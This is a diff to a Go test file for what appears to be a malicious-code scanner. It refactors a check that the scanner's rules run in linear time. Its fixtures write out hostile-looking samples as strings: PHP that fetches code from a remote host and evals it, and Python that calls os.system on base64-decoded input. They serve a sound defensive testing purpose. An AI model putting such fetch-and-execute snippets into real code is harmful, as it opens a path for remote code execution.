@@ -116,6 +116,9 @@ var flowShapes = map[string]struct {
 	"many PHP tags": {"a.php", func(n int) string {
 		return "<?php\n$b = file_get_contents($u);\n" + fill("?> ' <? ", n) + "eval($b);\n"
 	}},
+	"many PHP attribute openers on a line": {"a.php", func(n int) string {
+		return "<?php\n$b = file_get_contents('https://cdn.example.net/x');\neval($b);\n" + fill("#[", n)
+	}},
 	"many functions": {"a.py", func(n int) string {
 		return "import os\n" + fill("def f(a):\n    os.system(a)\n", n) + "f(base64.b64decode(S))\n"
 	}},
@@ -141,31 +144,49 @@ func flowTime(file, text string) time.Duration {
 	return best
 }
 
-// Twice the text takes about twice as long; a rule that looks again at the
-// whole statement or the whole pipeline for each part of it takes four times
-// as long. The text is doubled until it takes long enough to time.
+// linearSizes says how far a text is doubled: from first, at least to floor, and on to largest while a run takes less
+// than enough. A square with a small factor is seen only when the text is long enough for the square to be most of
+// the time, so a fast shape is doubled further than a slow one.
+type linearSizes struct {
+	first, floor, largest int
+	enough                time.Duration
+}
+
+// linearIn fails the test when twice the text takes more than about three times as long. Twice the text takes twice
+// as long in a rule that reads it once, and four times as long in one that looks again at the whole line, statement
+// or pipeline for each part of it.
+func linearIn(t *testing.T, sizes linearSizes, timeOf func(size int) time.Duration) {
+	t.Helper()
+	prev := timeOf(sizes.first)
+	for size := 2 * sizes.first; size <= sizes.largest; size *= 2 {
+		cur := timeOf(size)
+		t.Logf("%d bytes: %v", size, cur)
+		// A busy machine slows one of the two runs, so both are timed again, a few times,
+		// before the rule is blamed. A rule that is more than linear is slow by the same
+		// factor in every one of these pairs, and still fails.
+		for again := 0; again < 4 && cur > 10*time.Millisecond && float64(cur) > 3.3*float64(prev); again++ {
+			prev, cur = timeOf(size/2), timeOf(size)
+		}
+		if cur > 10*time.Millisecond && float64(cur) > 3.3*float64(prev) {
+			t.Fatalf("%d bytes take %v and the half of them %v: more than linear", size, cur, prev)
+		}
+		if size >= sizes.floor && cur > sizes.enough {
+			return
+		}
+		prev = cur
+	}
+}
+
+// The rules read a text of every shape in a time that grows with its length and not with its square. With the race
+// detector the rules are about ten times slower, and the text is doubled twice at least.
 func TestFlowRulesAreLinear(t *testing.T) {
-	largest := 32 << 10
+	sizes := linearSizes{first: 4 << 10, floor: 32 << 10, largest: 128 << 10, enough: 20 * time.Millisecond}
 	if raceBuild {
-		largest = 8 << 10
+		sizes = linearSizes{first: 2 << 10, floor: 8 << 10, largest: 32 << 10, enough: 60 * time.Millisecond}
 	}
 	for name, shape := range flowShapes {
 		t.Run(name, func(t *testing.T) {
-			prev := flowTime(shape.file, shape.make(4<<10))
-			for size := 8 << 10; size <= largest; size *= 2 {
-				cur := flowTime(shape.file, shape.make(size))
-				t.Logf("%d bytes: %v", size, cur)
-				// A busy machine slows one of the two runs, so both are timed again, a few times,
-				// before the rule is blamed. A rule that is more than linear is slow by the same
-				// factor in every one of these pairs, and still fails.
-				for again := 0; again < 4 && cur > 10*time.Millisecond && float64(cur) > 3.3*float64(prev); again++ {
-					prev, cur = flowTime(shape.file, shape.make(size/2)), flowTime(shape.file, shape.make(size))
-				}
-				if cur > 10*time.Millisecond && float64(cur) > 3.3*float64(prev) {
-					t.Fatalf("%d bytes take %v and the half of them %v: more than linear", size, cur, prev)
-				}
-				prev = cur
-			}
+			linearIn(t, sizes, func(size int) time.Duration { return flowTime(shape.file, shape.make(size)) })
 		})
 	}
 }
